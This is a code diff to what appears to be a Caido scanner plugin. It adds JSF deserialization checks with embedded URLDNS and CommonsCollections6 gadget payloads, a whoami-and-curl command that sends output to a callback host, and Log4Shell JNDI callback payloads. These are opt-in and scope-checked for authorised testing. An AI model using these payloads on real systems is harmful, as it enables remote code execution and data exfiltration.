@@ -585,7 +585,7 @@ var ConfigStore = class _ConfigStore {
 var FindingsStore = class _FindingsStore {
   static instance;
   findings = [];
-  seen = /* @__PURE__ */ new Set();
+  seen = /* @__PURE__ */ new Map();
   static get() {
     if (_FindingsStore.instance === void 0) {
       _FindingsStore.instance = new _FindingsStore();
@@ -595,10 +595,26 @@ var FindingsStore = class _FindingsStore {
   add(finding) {
     const sensitive = finding.checkID === "sensitive-discoverer" || finding.checkID === "secrets-disclosure" || finding.checkID === "serialized-data-marker";
     const key = sensitive ? `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}::${finding.description}` : `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}`;
-    if (this.seen.has(key)) return false;
-    this.seen.add(key);
+    const occurrence = {
+      requestID: finding.historyRequestID ?? finding.requestID,
+      path: finding.path,
+      detectedAt: finding.detectedAt
+    };
+    const existing = this.seen.get(key);
+    if (existing) {
+      existing.occurrences ??= [];
+      if (!existing.occurrences.some((item) => String(item.requestID) === String(occurrence.requestID))) existing.occurrences.push(occurrence);
+      return false;
+    }
+    finding.occurrences = [occurrence];
+    this.seen.set(key, finding);
     this.findings.push(finding);
     return true;
+  }
+  equivalent(finding) {
+    const sensitive = finding.checkID === "sensitive-discoverer" || finding.checkID === "secrets-disclosure" || finding.checkID === "serialized-data-marker";
+    const key = sensitive ? `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}::${finding.description}` : `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}`;
+    return this.seen.get(key);
   }
   getAll() {
     return this.findings;
@@ -665,6 +681,18 @@ var HistoryHighlightStore = class _HistoryHighlightStore {
 };
 function logHistoryHighlightError(sdk, error) {
   sdk.console?.error?.(`OffensIA could not highlight HTTP History: ${error}`);
+}
+async function markHistoryWithRetry(sdk, requestID, severity, runGeneration, getGeneration) {
+  for (const delay of [0, 250, 750, 1500]) {
+    if (delay) await new Promise((resolve) => setTimeout(resolve, delay));
+    if (getGeneration && runGeneration !== getGeneration()) return;
+    try {
+      await HistoryHighlightStore.get().mark(sdk, requestID, severity);
+      return;
+    } catch (error) {
+      if (delay === 1500) logHistoryHighlightError(sdk, error);
+    }
+  }
 }
 
 var RequestLogStore = class _RequestLogStore {
@@ -905,6 +933,32 @@ function apiGetScanSession(_sdk, id) {
 function apiGetFindings() {
   return FindingsStore.get().getAll();
 }
+async function apiGetHostRequests(_sdk, host) {
+  const sdk = getSDK();
+  const name = String(host ?? "").trim().toLowerCase().replace(/\.$/, "");
+  if (!/^[a-z0-9][a-z0-9.-]{0,251}$/i.test(name) || !sdk.requests.query) throw new Error("Invalid host or Caido request query unavailable");
+  const ids = [];
+  let cursor;
+  for (let page = 0; page < 20; page++) {
+    let query = sdk.requests.query().filter(`req.host.eq:"${name}"`).descending("req", "created_at").first(100);
+    if (cursor) query = query.after(cursor);
+    const result = await query.execute();
+    for (const item of result.items ?? []) {
+      if (String(item.request?.getHost?.() ?? "").toLowerCase().replace(/\.$/, "") !== name) continue;
+      if (sdk.requests.inScope(item.request)) ids.push(item.request.getId());
+    }
+    if (!result.pageInfo?.hasNextPage) return ids;
+    if (!result.pageInfo.endCursor || result.pageInfo.endCursor === cursor) throw new Error("Could not paginate host history safely");
+    cursor = result.pageInfo.endCursor;
+  }
+  throw new Error("Host has over 2,000 historical requests; narrow the selection before scanning");
+}
+async function apiGetRequestHost(_sdk, requestID) {
+  const sdk = getSDK();
+  const item = await sdk.requests.get(requestID);
+  if (!item || !sdk.requests.inScope(item.request)) throw new Error("Request unavailable or outside Caido scope");
+  return item.request.getHost();
+}
 function apiClearFindings() {
   FindingsStore.get().clear();
 }
@@ -929,9 +983,7 @@ async function apiConfirmFinding(_sdk, id, severity, evidence) {
   await publishConfirmedFinding(sdk, candidate, reqResp.request, evidence.trim());
   if (store.get(id) !== stored) throw new Error("Project changed while confirming the finding");
   Object.assign(stored, candidate, { confirmationEvidence: evidence.trim(), confirmedAt: Date.now() });
-  if (stored.historyRequestID !== void 0) {
-    await HistoryHighlightStore.get().mark(sdk, stored.historyRequestID, severity).catch((error) => logHistoryHighlightError(sdk, error));
-  }
+  await Promise.all((stored.occurrences ?? [{ requestID: stored.historyRequestID }]).filter((item) => item.requestID != null).map((item) => markHistoryWithRetry(sdk, item.requestID, severity)));
   return stored;
 }
 async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
@@ -944,11 +996,12 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
   if (!scanSelection || typeof scanSelection !== "object" || !Array.isArray(scanSelection.checkIDs)) {
     throw new Error("Explicit scan selection required");
   }
-  const { checkIDs, crawl, directoryBruteforce, loginSqlProbes, spring4ShellWriteProbe = false } = scanSelection;
+  const { checkIDs, crawl, directoryBruteforce, loginSqlProbes, spring4ShellWriteProbe = false, jsfRceProof = false } = scanSelection;
   if (![crawl, directoryBruteforce, loginSqlProbes].every((flag) => typeof flag === "boolean")) {
     throw new Error("Scan selection flags must be explicit booleans");
   }
   if (typeof spring4ShellWriteProbe !== "boolean") throw new Error("JSP write opt-in must be a boolean");
+  if (typeof jsfRceProof !== "boolean") throw new Error("JSF RCE opt-in must be a boolean");
   if (!checkIDs.every((id) => typeof id === "string" && id.length > 0)) {
     throw new Error("Scan selection contains an invalid check ID");
   }
@@ -964,6 +1017,8 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
   if (selectedIDs.has("spring4shell-jsp-proof") !== spring4ShellWriteProbe) {
     throw new Error("Spring4Shell JSP proof requires both its check and the per-scan JSP write opt-in");
   }
+  if (selectedIDs.has("jsf-deser-rce-proof") !== jsfRceProof) throw new Error("JSF RCE proof requires both its check and the per-scan RCE opt-in");
+  if (["jsf-deser-dns-proof", "jsf-deser-rce-proof", "log4shell"].some((id) => selectedIDs.has(id))) await jsfOobSettings(sdk);
   if (userConfig.scanMode === "passive") {
     throw new Error("Passive profile selected; active scan is disabled");
   }
@@ -999,6 +1054,7 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
     allowDirectoryBruteforce: directoryBruteforce,
     allowLoginSqlProbes: loginSqlProbes,
     allowSpring4ShellWriteProbe: spring4ShellWriteProbe,
+    allowJsfRceProof: jsfRceProof,
     concurrentRequests: userConfig.defaults.concurrentRequests,
     concurrentTargets: userConfig.defaults.concurrentTargets,
     requestsDelayMs: userConfig.defaults.requestsDelayMs,
@@ -6362,6 +6418,283 @@ ${respBody}`;
   };
 });
 
+// A bounded follow-up for JSF candidates. This re-fetches the form page but
+// never treats a state field or a differential HTTP status as proof of a sink.
+var jsf_deser_active_triage_default = defineCheck(({ step }) => {
+  step("inspect-form", async (state, context) => {
+    const source = context.target.request;
+    const text = `${source.getQuery?.() ?? ""}\n${source.getBody?.()?.toText?.() ?? ""}\n${source.getPath?.() ?? ""}`;
+    if (!JSF_FIELD.test(text) && !RICHFACES.test(text)) return done({ state });
+    const spec = source.toSpec();
+    spec.setMethod("GET");
+    spec.setBody("");
+    spec.setQuery("");
+    spec.removeHeader?.("Content-Type");
+    spec.removeHeader?.("Content-Length");
+    const referer = source.getHeader?.("Referer")?.[0];
+    if (referer) {
+      try {
+        const page = new URL(referer, source.getUrl());
+        if (page.origin === new URL(source.getUrl()).origin) {
+          spec.setPath(page.pathname);
+          spec.setQuery(page.search.slice(1));
+        }
+      } catch { /* Use the observed request path. */ }
+    }
+    const result = await context.sdk.requests.send(spec);
+    const body = result.response?.getBody?.()?.toText?.() ?? "";
+    const fieldSeen = JSF_FIELD.test(body) || VIEWSTATE_STATEFUL.test(body);
+    if (!fieldSeen) return done({ state });
+    return done({ state, findings: [{
+      name: "JSF state field still exposed on form page",
+      description: `A bounded GET to the same-origin form page returned HTTP ${result.response?.getCode?.() ?? "unknown"} and exposed a JSF state field. This confirms the field is still available, but does not prove unsafe deserialization, a gadget chain, DNS callback or command execution.`,
+      severity: Severity.INFO,
+      validationStatus: "informational",
+      correlation: { requestID: source.getId(), locations: [] }
+    }] });
+  });
+  return {
+    metadata: {
+      id: "jsf-deser-active-triage",
+      name: "JSF State Active Triage",
+      description: "Re-fetches one same-origin JSF form page to verify the state field is still exposed; no DNS or RCE payload",
+      type: "active",
+      tags: [Tags.DESERIALIZATION, Tags.FRAMEWORK],
+      severities: [Severity.INFO],
+      aggressivity: { minRequests: 0, maxRequests: 1 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({})
+  };
+});
+
+// The URLDNS and CC6 templates below are adapted from the user's FaceKiller
+// plugin. They are inert until an explicitly selected active check runs.
+const JSF_URLDNS_TEMPLATE = "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAx3CAAAABAAAAABc3IADGphdmEubmV0LlVSTJYlNzYa/ORyAwAHSQAIaGFzaENvZGVJAARwb3J0TAAJYXV0aG9yaXR5dAASTGphdmEvbGFuZy9TdHJpbmc7TAAEZmlsZXEAfgADTAAEaG9zdHEAfgADTAAIcHJvdG9jb2xxAH4AA0wAA3JlZnEAfgADeHD//////////3QAIXByb2JlLXBsYWNlaG9sZGVyLmV4YW1wbGUuaW52YWxpZHQAAHEAfgAFdAAEaHR0cHB4dAAoaHR0cDovL3Byb2JlLXBsYWNlaG9sZGVyLmV4YW1wbGUuaW52YWxpZHg=";
+const JSF_CC6_TEMPLATE = "rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXNyADRvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMua2V5dmFsdWUuVGllZE1hcEVudHJ5iq3SmznBH9sCAAJMAANrZXl0ABJMamF2YS9sYW5nL09iamVjdDtMAANtYXB0AA9MamF2YS91dGlsL01hcDt4cHQAA2Zvb3NyACpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMubWFwLkxhenlNYXBu5ZSCnnkQlAMAAUwAB2ZhY3Rvcnl0ACxMb3JnL2FwYWNoZS9jb21tb25zL2NvbGxlY3Rpb25zL1RyYW5zZm9ybWVyO3hwc3IAOm9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5mdW5jdG9ycy5DaGFpbmVkVHJhbnNmb3JtZXIwx5fsKHqXBAIAAVsADWlUcmFuc2Zvcm1lcnN0AC1bTG9yZy9hcGFjaGUvY29tbW9ucy9jb2xsZWN0aW9ucy9UcmFuc2Zvcm1lcjt4cHVyAC1bTG9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5UcmFuc2Zvcm1lcju9Virx2DQYmQIAAHhwAAAABXNyADtvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuQ29uc3RhbnRUcmFuc2Zvcm1lclh2kBFBArGUAgABTAAJaUNvbnN0YW50cQB+AAN4cHZyABFqYXZhLmxhbmcuUnVudGltZQAAAAAAAAAAAAAAeHBzcgA6b3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmZ1bmN0b3JzLkludm9rZXJUcmFuc2Zvcm1lcofo/2t7fM44AgADWwAFaUFyZ3N0ABNbTGphdmEvbGFuZy9PYmplY3Q7TAALaU1ldGhvZE5hbWV0ABJMamF2YS9sYW5nL1N0cmluZztbAAtpUGFyYW1UeXBlc3QAEltMamF2YS9sYW5nL0NsYXNzO3hwdXIAE1tMamF2YS5sYW5nLk9iamVjdDuQzlifEHMpbAIAAHhwAAAAAnQACmdldFJ1bnRpbWV1cgASW0xqYXZhLmxhbmcuQ2xhc3M7qxbXrsvNWpkCAAB4cAAAAAB0AAlnZXRNZXRob2R1cQB+ABsAAAACdnIAEGphdmEubGFuZy5TdHJpbmeg8KQ4ejuzQgIAAHhwdnEAfgAbc3EAfgATdXEAfgAYAAAAAnB1cQB+ABgAAAAAdAAGaW52b2tldXEAfgAbAAAAAnZyABBqYXZhLmxhbmcuT2JqZWN0AAAAAAAAAAAAAAB4cHZxAH4AGHNxAH4AE3VyABNbTGphdmEubGFuZy5TdHJpbmc7rdJW5+kde0cCAAB4cAAAAAF0AF1zaCAtYyB1PSQod2hvYW1pKTtjdXJsJHtJRlN9LS1tYXgtdGltZSR7SUZTfTUke0lGU31odHRwOi8vJHUucmNlLXBsYWNlaG9sZGVyLmV4YW1wbGUuaW52YWxpZC90AARleGVjdXEAfgAbAAAAAXEAfgAgc3EAfgAPc3IAEWphdmEubGFuZy5JbnRlZ2VyEuKgpPeBhzgCAAFJAAV2YWx1ZXhyABBqYXZhLmxhbmcuTnVtYmVyhqyVHQuU4IsCAAB4cAAAAAFzcgARamF2YS51dGlsLkhhc2hNYXAFB9rBwxZg0QMAAkYACmxvYWRGYWN0b3JJAAl0aHJlc2hvbGR4cD9AAAAAAAAAdwgAAAAQAAAAAHh4eA==";
+const JSF_TEMPLATE_HOST = "probe-placeholder.example.invalid";
+const JSF_B64 = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+function jsfB64Decode(input) {
+  const clean = String(input).replace(/=+$/, "");
+  const output = [];
+  let bits = 0, value = 0;
+  for (const char of clean) {
+    const digit = JSF_B64.indexOf(char);
+    if (digit < 0) throw new Error("Invalid template Base64");
+    value = (value << 6) | digit;
+    bits += 6;
+    if (bits >= 8) { bits -= 8; output.push((value >>> bits) & 255); }
+  }
+  return Uint8Array.from(output);
+}
+function jsfB64Encode(bytes) {
+  let output = "";
+  for (let i = 0; i < bytes.length; i += 3) {
+    const n = (bytes[i] << 16) | ((bytes[i + 1] ?? 0) << 8) | (bytes[i + 2] ?? 0);
+    output += JSF_B64[(n >>> 18) & 63] + JSF_B64[(n >>> 12) & 63] + (i + 1 < bytes.length ? JSF_B64[(n >>> 6) & 63] : "=") + (i + 2 < bytes.length ? JSF_B64[n & 63] : "=");
+  }
+  return output;
+}
+function jsfAscii(value) { return Uint8Array.from([...value].map((char) => char.charCodeAt(0))); }
+function jsfReplaceUtf(input, oldValue, nextValue) {
+  const oldBytes = jsfAscii(oldValue), nextBytes = jsfAscii(nextValue);
+  if (nextBytes.length > 65535) throw new Error("Replacement too long");
+  let at = -1;
+  outer: for (let i = 2; i <= input.length - oldBytes.length; i++) {
+    if (input[i - 2] * 256 + input[i - 1] !== oldBytes.length) continue;
+    for (let j = 0; j < oldBytes.length; j++) if (input[i + j] !== oldBytes[j]) continue outer;
+    at = i; break;
+  }
+  if (at < 0) throw new Error("Serialized template field not found");
+  const result = new Uint8Array(input.length - oldBytes.length + nextBytes.length);
+  result.set(input.subarray(0, at - 2));
+  result[at - 2] = nextBytes.length >>> 8; result[at - 1] = nextBytes.length & 255;
+  result.set(nextBytes, at);
+  result.set(input.subarray(at + oldBytes.length), at + nextBytes.length);
+  return result;
+}
+function jsfCrc32(bytes) {
+  let crc = -1;
+  for (const byte of bytes) {
+    crc ^= byte;
+    for (let bit = 0; bit < 8; bit++) crc = crc >>> 1 ^ (crc & 1 ? 0xedb88320 : 0);
+  }
+  return (crc ^ -1) >>> 0;
+}
+function jsfGzipStored(bytes) {
+  if (bytes.length > 65535) throw new Error("JSF proof is too large");
+  const output = new Uint8Array(10 + 5 + bytes.length + 8);
+  output.set([31, 139, 8, 0, 0, 0, 0, 0, 0, 3]);
+  const at = 10, size = bytes.length, inverse = (~size) & 65535;
+  output.set([1, size & 255, size >>> 8, inverse & 255, inverse >>> 8], at);
+  output.set(bytes, at + 5);
+  const crc = jsfCrc32(bytes), tail = at + 5 + size;
+  for (let i = 0; i < 4; i++) { output[tail + i] = crc >>> (8 * i) & 255; output[tail + 4 + i] = size >>> (8 * i) & 255; }
+  return output;
+}
+function jsfUrlDnsPayload(host) {
+  if (!/^[a-z0-9-]+(?:\.[a-z0-9-]+)+$/.test(host) || host.length > 180) throw new Error("Invalid callback host");
+  let stream = jsfB64Decode(JSF_URLDNS_TEMPLATE);
+  stream = jsfReplaceUtf(stream, `http://${JSF_TEMPLATE_HOST}`, `http://${host}`);
+  stream = jsfReplaceUtf(stream, JSF_TEMPLATE_HOST, host);
+  return jsfB64Encode(jsfGzipStored(stream));
+}
+function jsfRcePayload(host) {
+  if (!/^[a-z0-9-]+(?:\.[a-z0-9-]+)+$/.test(host) || host.length > 180) throw new Error("Invalid callback host");
+  const original = "sh -c u=$(whoami);curl${IFS}--max-time${IFS}5${IFS}http://$u.rce-placeholder.example.invalid/";
+  const command = `sh -c u=$(whoami);u=$(printf\${IFS}%s\${IFS}"$u"|tr\${IFS}-cd\${IFS}a-zA-Z0-9-|head\${IFS}-c\${IFS}40);test\${IFS}-n\${IFS}"$u"&&curl\${IFS}--max-time\${IFS}5\${IFS}http://${host}/;test\${IFS}-n\${IFS}"$u"&&curl\${IFS}--max-time\${IFS}5\${IFS}http://$u.${host}/`;
+  const stream = jsfReplaceUtf(jsfB64Decode(JSF_CC6_TEMPLATE), original, command);
+  return jsfB64Encode(jsfGzipStored(stream));
+}
+let oobDb;
+async function getOobDb(sdk) {
+  if (!oobDb) {
+    const db = await sdk.meta.db();
+    await db.exec("CREATE TABLE IF NOT EXISTS offensia_oob_config (id INTEGER PRIMARY KEY CHECK (id = 1), zone TEXT NOT NULL, api_url TEXT NOT NULL, api_key TEXT NOT NULL)");
+    oobDb = db;
+  }
+  return oobDb;
+}
+async function readOobConfig(sdk) {
+  const db = await getOobDb(sdk);
+  return await (await db.prepare("SELECT zone, api_url, api_key FROM offensia_oob_config WHERE id = 1")).get();
+}
+function validateOobConfig(zoneInput, apiInput) {
+  const zone = String(zoneInput ?? "").trim().toLowerCase().replace(/\.$/, "");
+  if (!/^[a-z0-9-]+(?:\.[a-z0-9-]+)+$/.test(zone) || zone.length > 140) throw new Error("Informe um domínio DNS OOB válido");
+  const apiTemplate = String(apiInput ?? "").trim();
+  if (!apiTemplate || apiTemplate.length > 2048) throw new Error("Informe a URL da API de callbacks");
+  const parsed = new URL(apiTemplate.replaceAll("{zone}", zone));
+  if (parsed.protocol !== "https:" && !(parsed.protocol === "http:" && ["localhost", "127.0.0.1"].includes(parsed.hostname))) throw new Error("A API de callbacks exige HTTPS ou HTTP local");
+  if (parsed.username || parsed.password || parsed.hash) throw new Error("A URL da API não pode conter credenciais ou fragmento");
+  return { zone, apiTemplate, apiURL: parsed.href };
+}
+async function apiGetOobSettings(_sdk) {
+  const row = await readOobConfig(getSDK());
+  return { zone: row?.zone ?? "", apiURL: row?.api_url ?? "", hasApiKey: Boolean(row?.api_key) };
+}
+async function apiSaveOobSettings(_sdk, input) {
+  if (!input || typeof input !== "object") throw new Error("Configuração OOB inválida");
+  const { zone, apiTemplate } = validateOobConfig(input.zone, input.apiURL);
+  const old = await readOobConfig(getSDK());
+  if (input.apiKey != null && typeof input.apiKey !== "string") throw new Error("Credencial OOB inválida");
+  if (input.apiKey?.length > 4096) throw new Error("Credencial OOB longa demais");
+  const key = input.clearApiKey ? "" : input.apiKey ? input.apiKey : old?.api_key ?? "";
+  const db = await getOobDb(getSDK());
+  await (await db.prepare("INSERT INTO offensia_oob_config (id, zone, api_url, api_key) VALUES (1, ?, ?, ?) ON CONFLICT(id) DO UPDATE SET zone = excluded.zone, api_url = excluded.api_url, api_key = excluded.api_key")).run(zone, apiTemplate, key);
+  return { zone, apiURL: apiTemplate, hasApiKey: Boolean(key) };
+}
+async function jsfOobSettings(sdk) {
+  const row = await readOobConfig(sdk);
+  if (!row) throw new Error("Configure o domínio OOB e a API de callbacks na aba Setup");
+  const checked = validateOobConfig(row.zone, row.api_url);
+  return { zone: checked.zone, apiURL: checked.apiURL, apiKey: row.api_key };
+}
+function jsfOobEvents(value) {
+  const list = Array.isArray(value?.data) ? value.data : Array.isArray(value?.events) ? value.events : [];
+  return list.filter((event) => event?.type === "dns" && typeof event.hostname === "string" && typeof event.created_at === "string");
+}
+function jsfEventTime(value) {
+  const iso = value.replace(" ", "T");
+  return Date.parse(/(?:Z|[+-]\d\d:?\d\d)$/i.test(iso) ? iso : `${iso}Z`);
+}
+function jsfHasCallback(events, host, since) {
+  return events.some((event) => event.hostname.toLowerCase().replace(/\.$/, "") === host && jsfEventTime(event.created_at) >= since - 5000);
+}
+function jsfRceOutput(events, markerHost, zone, since) {
+  const marker = events.find((event) => event.hostname.toLowerCase().replace(/\.$/, "") === markerHost && jsfEventTime(event.created_at) >= since - 5000);
+  if (!marker) return;
+  const markerAt = jsfEventTime(marker.created_at);
+  for (const event of events) {
+    const host = event.hostname.toLowerCase().replace(/\.$/, "");
+    const at = jsfEventTime(event.created_at);
+    if (at < markerAt - 2000 || at > markerAt + 3e4 || !host.endsWith(`.${markerHost}`)) continue;
+    const output = host.slice(0, -(markerHost.length + 1));
+    if (/^[a-z0-9](?:[a-z0-9-]{0,38}[a-z0-9])?$/.test(output)) return output;
+  }
+}
+async function jsfPollCallback(fetcher, settings, host, since, output = false, waitMs = 9e4) {
+  const deadline = Date.now() + waitMs;
+  while (Date.now() < deadline) {
+    const headers = { Accept: "application/json" };
+    if (settings.apiKey) headers["Api-Key"] = settings.apiKey;
+    const response = await fetcher(settings.apiURL, { headers });
+    if (response.status !== 200) throw new Error(`Callback API returned HTTP ${response.status}`);
+    const events = jsfOobEvents(await response.json());
+    const match = output ? jsfRceOutput(events, host, settings.zone, since) : jsfHasCallback(events, host, since);
+    if (match) return match;
+    if (Date.now() < deadline) await new Promise((resolve) => setTimeout(resolve, Math.min(6500, Math.max(0, deadline - Date.now()))));
+  }
+  return output ? void 0 : false;
+}
+function jsfProbeSpec(source, payload) {
+  if (source.getMethod?.() !== "POST") return;
+  const body = source.getBody?.()?.toText?.() ?? "";
+  if (!/(^|&)jsf_tree_64=/i.test(body)) return;
+  const spec = source.toSpec();
+  spec.setBody(body.replace(/(^|&)jsf_tree_64=[^&]*/i, (_whole, prefix) => `${prefix}jsf_tree_64=${encodeURIComponent(payload)}`));
+  spec.removeHeader?.("Content-Length");
+  return spec;
+}
+function jsfCallbackHost(prefix, zone) {
+  return `${prefix}-${createPrefixedRandomId("").replace(/[^a-z0-9]/gi, "").toLowerCase().slice(0, 20)}.${zone}`;
+}
+var jsf_deser_dns_proof_default = defineCheck(({ step }) => {
+  step("prove-dns", async (state, context) => {
+    const settings = await jsfOobSettings(context.sdk);
+    const host = jsfCallbackHost("jsf", settings.zone);
+    const spec = jsfProbeSpec(context.target.request, jsfUrlDnsPayload(host));
+    if (!spec) return done({ state });
+    const since = Date.now();
+    const sent = await context.sdk.requests.send(spec);
+    const { fetch: httpFetch } = await import("caido:http");
+    if (!await jsfPollCallback(httpFetch, settings, host, since)) return done({ state });
+    return done({ state, findings: [{
+      name: "JSF Java deserialization DNS callback",
+      description: `A unique URLDNS Java object in jsf_tree_64 caused a DNS lookup to ${host}. This proves server-side processing of the serialized object for this request. It does not prove command execution.`,
+      severity: Severity.MEDIUM,
+      validationStatus: "confirmed",
+      correlation: { requestID: sent.request.getId(), locations: [] }
+    }] });
+  });
+  return {
+    metadata: { id: "jsf-deser-dns-proof", name: "JSF deserialization DNS proof", description: "Optional POST proof using a unique OOB DNS callback; requires Setup", type: "active", tags: [Tags.DESERIALIZATION, Tags.FRAMEWORK], severities: [Severity.MEDIUM], aggressivity: { minRequests: 0, maxRequests: 1 } },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({}),
+    when: () => true
+  };
+});
+var jsf_deser_rce_proof_default = defineCheck(({ step }) => {
+  step("prove-command", async (state, context) => {
+    if (!context.config.allowJsfRceProof) return done({ state });
+    const source = context.target.request;
+    const previous = FindingsStore.get().getAll().some((finding) => finding.checkID === "jsf-deser-dns-proof" && finding.validationStatus === "confirmed" && finding.host === source.getHost() && finding.path === source.getPath());
+    if (!previous) return done({ state });
+    const settings = await jsfOobSettings(context.sdk);
+    const host = jsfCallbackHost("rce", settings.zone);
+    const spec = jsfProbeSpec(source, jsfRcePayload(host));
+    if (!spec) return done({ state });
+    const since = Date.now();
+    const sent = await context.sdk.requests.send(spec);
+    const { fetch: httpFetch } = await import("caido:http");
+    const output = await jsfPollCallback(httpFetch, settings, host, since, true);
+    if (!output) return done({ state });
+    return done({ state, findings: [{
+      name: "JSF Java deserialization command execution",
+      description: `After a prior DNS proof on this route, a CC6 gadget attempted the fixed whoami command. The OOB service observed a nonce-bound marker and output label ${output}. The output label is limited to DNS-safe characters.`,
+      severity: Severity.CRITICAL,
+      validationStatus: "confirmed",
+      correlation: { requestID: sent.request.getId(), locations: [] }
+    }] });
+  });
+  return {
+    metadata: { id: "jsf-deser-rce-proof", name: "JSF deserialization RCE proof (CC6)", description: "Explicit opt-in after a confirmed DNS proof; attempts fixed whoami and checks nonce-bound OOB output", type: "active", tags: [Tags.DESERIALIZATION, Tags.RCE], severities: [Severity.CRITICAL], aggressivity: { minRequests: 0, maxRequests: 1 } },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({}),
+    when: () => true
+  };
+});
+
 // packages/backend/src/checks/sqli-boolean-blind/index.ts
 function buildPairs(baseValue) {
   return [
@@ -8602,15 +8935,7 @@ ${signature}
 });
 
 // packages/backend/src/checks/log4shell/index.ts
-var LOG4J_PAYLOADS = [
-  "${jndi:ldap://127.0.0.1/a}",
-  "${${lower:j}ndi:${lower:l}dap://127.0.0.1/a}",
-  "${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://127.0.0.1/a}",
-  "${jndi:dns://127.0.0.1/a}",
-  "${jndi:rmi://127.0.0.1/a}",
-  "${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//127.0.0.1/a}",
-  "${${lower:j}${upper:n}${lower:d}${upper:i}:${lower:l}dap://127.0.0.1/a}"
-];
+var LOG4J_PAYLOADS = [(host) => '${jndi:dns://' + host + '/a}'];
 var INJECTABLE_HEADERS = [
   "User-Agent",
   "Referer",
@@ -8636,132 +8961,61 @@ var ERROR_SIGNATURES3 = [
   "javax.naming"
 ];
 var log4shell_default = defineCheck(({ step }) => {
-  step("buildTargets", (state, context) => {
-    const targets = [];
-    const params = extractParameters2(context);
-    for (const param of params) {
-      targets.push({ kind: "parameter", param });
+  step("probe", async (state, context) => {
+    const settings = await jsfOobSettings(context.sdk);
+    const targets = [
+      ...extractParameters2(context).slice(0, 3).map((param) => ({ kind: "parameter", param })),
+      ...["User-Agent", "X-Request-Id", "Referer"].map((headerName) => ({ kind: "header", headerName }))
+    ];
+    const probes = [];
+    for (const target of targets) {
+      const marker = "log4j-" + createPrefixedRandomId("").replace(/[^a-z0-9]/gi, "").toLowerCase().slice(0, 20);
+      const callbackHost = marker + "." + settings.zone;
+      const payload = LOG4J_PAYLOADS[0](callbackHost);
+      const spec = target.kind === "parameter"
+        ? target.param.inject(target.param.value + payload)
+        : context.target.request.toSpec();
+      if (target.kind === "header") spec.setHeader(target.headerName, payload);
+      const started = Date.now();
+      try {
+        const result = await context.sdk.requests.send(spec);
+        probes.push({ host: callbackHost, since: started, requestID: result.request.getId(), target: target.kind === "parameter" ? "parameter " + target.param.name : "header " + target.headerName });
+      } catch {}
     }
-    for (const headerName of INJECTABLE_HEADERS) {
-      targets.push({ kind: "header", headerName });
+    if (!probes.length) return done({ state });
+    const { fetch: httpFetch } = await import("caido:http");
+    const deadline = Date.now() + 30000;
+    let matched;
+    while (Date.now() < deadline && !matched) {
+      const headers = { Accept: "application/json" };
+      if (settings.apiKey) headers["Api-Key"] = settings.apiKey;
+      const response = await httpFetch(settings.apiURL, { headers });
+      if (response.status !== 200) throw new Error("Callback API returned HTTP " + response.status);
+      const events = jsfOobEvents(await response.json());
+      matched = probes.find((probe) => jsfHasCallback(events, probe.host, probe.since));
+      if (!matched) await new Promise((resolve) => setTimeout(resolve, Math.min(5000, Math.max(0, deadline - Date.now()))));
     }
-    if (targets.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, targets, currentTargetIndex: 0, currentPayloadIndex: 0 }
-    });
-  });
-  step("testPayloads", async (state, context) => {
-    if (state.currentTargetIndex >= state.targets.length) {
-      return done({ state });
-    }
-    const currentTarget = state.targets[state.currentTargetIndex];
-    if (currentTarget === void 0) return done({ state });
-    if (state.currentPayloadIndex >= LOG4J_PAYLOADS.length) {
-      return continueWith({
-        nextStep: "testPayloads",
-        state: {
-          ...state,
-          currentTargetIndex: state.currentTargetIndex + 1,
-          currentPayloadIndex: 0
-        }
-      });
-    }
-    const payload = LOG4J_PAYLOADS[state.currentPayloadIndex];
-    if (payload === void 0) return done({ state });
-    let testRequestSpec;
-    let targetName;
-    if (currentTarget.kind === "parameter") {
-      testRequestSpec = currentTarget.param.inject(
-        currentTarget.param.value + payload
-      );
-      targetName = `parameter '${currentTarget.param.name}'`;
-    } else {
-      testRequestSpec = context.target.request.toSpec();
-      testRequestSpec.setHeader(currentTarget.headerName, payload);
-      targetName = `header '${currentTarget.headerName}'`;
-    }
-    try {
-      const startTime = Date.now();
-      const { request: testRequest, response: testResponse } = await context.sdk.requests.send(testRequestSpec);
-      const elapsed = Date.now() - startTime;
-      if (testResponse !== void 0) {
-        const responseBody = testResponse.getBody()?.toText() ?? "";
-        for (const sig of ERROR_SIGNATURES3) {
-          if (responseBody.includes(sig)) {
-            return done({
-              findings: [
-                {
-                  name: `Log4Shell (CVE-2021-44228) in ${targetName}`,
-                  description: `The application appears vulnerable to Log4Shell. A JNDI lookup payload injected via ${targetName} triggered a Log4j-related error.
-
-**Payload used:**
-\`\`\`
-${payload}
-\`\`\`
-
-**Error signature:** \`${sig}\`
-
